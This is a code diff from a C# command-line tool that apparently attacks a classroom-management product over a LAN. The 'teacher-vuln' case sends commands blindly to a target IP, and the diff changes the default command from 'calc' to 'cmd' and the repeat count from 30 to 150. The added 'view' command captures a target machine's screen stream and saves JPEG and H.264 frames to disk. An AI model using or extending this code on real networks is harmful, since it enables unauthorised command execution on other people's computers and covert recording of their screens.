@@ -195,8 +195,8 @@ switch (cmd)
     case "teacher-vuln":
     {
         var ip = args.Length > 1 ? args[1] : "192.168.1.100";
-        var runCmd = args.Length > 2 ? args[2] : "calc";
-        var n = args.Length > 3 && int.TryParse(args[3], out var t) ? t : 30;
+        var runCmd = args.Length > 2 ? args[2] : "cmd";
+        var n = args.Length > 3 && int.TryParse(args[3], out var t) ? t : 150;
         var engine = new TeacherVulnEngine(ip);
         Console.WriteLine(await engine.BlindExecAsync(runCmd, n, CancellationToken.None,
             (d, total) => Console.WriteLine($"  进度 {d}/{total}")));
@@ -218,6 +218,55 @@ switch (cmd)
         var (ok, data, err) = await MediaFs.DownloadAsync(ip, remote);
         if (ok) { var outPath = Path.GetFileName(remote); File.WriteAllBytes(outPath, data!); Console.WriteLine($"[OK] 已存 {outPath} ({data!.Length}B)"); }
         else Console.WriteLine($"[FAIL] {err}");
+        break;
+    }
+    case "view":
+    {
+        // view <学生IP> [秒数=8] [频道=1] [输出目录=%TEMP%\jyk-view]
+        // 真实 UMSP 屏幕流：MESS feature8 触发 → TCP 4806 SHCO channel 10 → TKPC 分片重组 → HJRF(JPEG)/HHRF(H.264)
+        var ip = args.Length > 1 ? args[1] : "192.168.1.100";
+        int secs = args.Length > 2 ? int.Parse(args[2]) : 8;
+        int ch = args.Length > 3 ? int.Parse(args[3]) : 1;
+        string outDir = args.Length > 4 ? args[4] : Path.Combine(Path.GetTempPath(), "jyk-view");
+        Directory.CreateDirectory(outDir);
+        using var stream = new JiYuScreenStream(ip) { ChannelId = ch };
+        // 可选第 5 个参数：本机源 IP（多网卡 / 本机回环测试时强制指定来源地址）
+        if (args.Length > 5 && !string.IsNullOrWhiteSpace(args[5])) stream.LocalIp = args[5].Trim();
+        int jpgSaved = 0, h264Saved = 0, h264Bytes = 0;
+        string? h264Path = Path.Combine(outDir, "stream.h264");
+        stream.OnLog += m => Console.WriteLine("  [umsp] " + m);
+        stream.OnJpegFrame += jpg =>
+        {
+            try
+            {
+                if (jpgSaved < 3)
+                {
+                    jpgSaved++;
+                    var p = Path.Combine(outDir, $"frame-{jpgSaved}.jpg");
+                    File.WriteAllBytes(p, jpg);
+                    Console.WriteLine($"  [jpeg] #{jpgSaved} {jpg.Length}B → {p}");
+                }
+            }
+            catch (Exception ex) { Console.WriteLine("  [jpeg] 保存失败: " + ex.Message); }
+        };
+        stream.OnH264Frame += h =>
+        {
+            try
+            {
+                if (h264Saved == 0) Console.WriteLine($"  [h264] 首帧 {h.Length}B 头16字节: {Convert.ToHexString(h, 0, Math.Min(16, h.Length))}");
+                using (var fs = new FileStream(h264Path!, FileMode.Append, FileAccess.Write, FileShare.Read))
+                    fs.Write(h, 0, h.Length);
+                h264Saved++; h264Bytes += h.Length;
+            }
+            catch (Exception ex) { Console.WriteLine("  [h264] 写文件失败: " + ex.Message); }
+        };
+        Console.WriteLine($"== UMSP 观看 {ip} 频道 {ch}（会话端口 {stream.SessionPort}）{secs}s ==");
+        bool ok = await stream.ConnectAsync();
+        if (!ok) { Console.WriteLine("[FAIL] 连接失败"); break; }
+        for (int i = 0; i < secs * 10; i++) await Task.Delay(100);
+        Console.WriteLine($"[结果] 外层包 {stream.OuterPackets} / TKPC {stream.TkpcPackets} / 记录 {stream.Records} / JPEG {stream.JpegFrames} / H.264 {stream.H264Frames} / 控制 {stream.ControlRecords} / 坏片 {stream.BadFragments}");
+        if (h264Saved > 0) Console.WriteLine($"[结果] H.264 共 {h264Saved} 帧 {h264Bytes}B → {h264Path}");
+        Console.WriteLine(stream.Records > 0 ? "[OK] 真实 UMSP 屏幕流已收到并完成重组" : "[FAIL] 未收到任何桌面记录");
         break;
     }
     case "sim-lan":
